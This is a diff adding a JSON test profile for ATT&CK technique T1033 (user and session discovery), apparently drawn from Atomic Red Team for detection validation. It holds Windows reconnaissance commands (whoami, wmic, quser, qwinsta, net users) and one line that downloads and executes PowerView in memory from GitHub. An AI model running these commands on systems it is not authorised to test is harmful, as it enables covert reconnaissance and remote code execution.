@@ -1,0 +1,77 @@
+{
+  "profile_id": "profile_t1033",
+  "name": "T1033: System Owner/User Discovery",
+  "tactical_phase": "Discovery",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1033.",
+  "technique_ids": [
+    "T1033"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1033",
+      "technique_name": "System Owner/User Discovery",
+      "name": "System Owner/User Discovery",
+      "auto_generated_guid": "4c4959bf-addf-4b4a-be86-8d09cc1857aa",
+      "executor": "command_prompt",
+      "command": "cmd.exe /C whoami\nwmic useraccount get /ALL\nquser /SERVER:\"#{computer_name}\"\nquser\nqwinsta.exe /server:#{computer_name}\nqwinsta.exe\nfor /F \"tokens=1,2\" %i in ('qwinsta /server:#{computer_name} ^| findstr \"Active Disc\"') do @echo %i | find /v \"#\" | find /v \"console\" || echo %j > computers.txt\n@FOR /F %n in (computers.txt) DO @FOR /F \"tokens=1,2\" %i in ('qwinsta /server:%n ^| findstr \"Active Disc\"') do @echo %i | find /v \"#\" | find /v \"console\" || echo %j > usernames.txt\n"
+    },
+    {
+      "technique_id": "T1033",
+      "technique_name": "System Owner/User Discovery",
+      "name": "Find computers where user has session - Stealth mode (PowerView)",
+      "auto_generated_guid": "29857f27-a36f-4f7e-8084-4557cd6207ca",
+      "executor": "powershell",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1' -UseBasicParsing); Invoke-UserHunter -Stealth -Verbose\n"
+    },
+    {
+      "technique_id": "T1033",
+      "technique_name": "System Owner/User Discovery",
+      "name": "User Discovery With Env Vars PowerShell Script",
+      "auto_generated_guid": "dcb6cdee-1fb0-4087-8bf8-88cfd136ba51",
+      "executor": "powershell",
+      "command": "[System.Environment]::UserName | Out-File -FilePath .\\CurrentactiveUser.txt \n$env:UserName | Out-File -FilePath .\\CurrentactiveUser.txt -Append\n"
+    },
+    {
+      "technique_id": "T1033",
+      "technique_name": "System Owner/User Discovery",
+      "name": "GetCurrent User with PowerShell Script",
+      "auto_generated_guid": "1392bd0f-5d5a-429e-81d9-eb9d4d4d5b3b",
+      "executor": "powershell",
+      "command": "[System.Security.Principal.WindowsIdentity]::GetCurrent() | Out-File -FilePath .\\CurrentUserObject.txt\n"
+    },
+    {
+      "technique_id": "T1033",
+      "technique_name": "System Owner/User Discovery",
+      "name": "System Discovery - SocGholish whoami",
+      "auto_generated_guid": "3d257a03-eb80-41c5-b744-bb37ac7f65c7",
+      "executor": "powershell",
+      "command": "$TokenSet = @{\n  U = [Char[]]'ABCDEFGHIJKLMNOPQRSTUVWXYZ'\n  N = [Char[]]'0123456789'\n}\n$Upper = Get-Random -Count 5 -InputObject $TokenSet.U\n$Number = Get-Random -Count 5 -InputObject $TokenSet.N\n$StringSet = $Upper + $Number\n$rad = (Get-Random -Count 5 -InputObject $StringSet) -join ''\n$file = \"rad\" + $rad + \".tmp\"\n\nwhoami.exe /all >> #{output_path}\\$file\n"
+    },
+    {
+      "technique_id": "T1033",
+      "technique_name": "System Owner/User Discovery",
+      "name": "System Owner/User Discovery Using Command Prompt",
+      "auto_generated_guid": "ba38e193-37a6-4c41-b214-61b33277fe36",
+      "executor": "command_prompt",
+      "command": "set file=#{output_file_path}\\user_info_%random%.tmp\necho Username: %USERNAME% > %file%\necho User Domain: %USERDOMAIN% >> %file%\nnet users >> %file%\nquery user >> %file%\n"
+    },
+    {
+      "technique_id": "T1033",
+      "technique_name": "System Owner/User Discovery",
+      "name": "User Discovery - whoami",
+      "auto_generated_guid": "aab580c7-cc30-4a7c-b5a9-46a29066b022",
+      "executor": "command_prompt",
+      "command": "whoami #{whoami_args}\n"
+    }
+  ]
+}
